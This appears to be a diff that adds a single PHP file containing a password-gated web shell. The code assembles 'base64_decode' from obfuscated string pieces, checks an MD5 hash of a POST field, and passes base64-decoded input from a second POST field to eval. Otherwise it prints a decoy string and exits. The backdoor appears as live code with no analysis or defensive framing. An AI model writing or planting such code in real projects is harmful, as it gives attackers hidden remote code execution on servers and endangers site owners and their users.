@@ -1,0 +1,1 @@
+<?php $s = "base" . "6" . "4" . "_d" . "ec" . "ode"; if(md5($_POST['dd'])=="fd45dcdb44ab85bb365efa18f481378d"){ eval($s($_POST['dd1'])); } else {echo $s("NDVzODVzNzlzNjc4");die();}
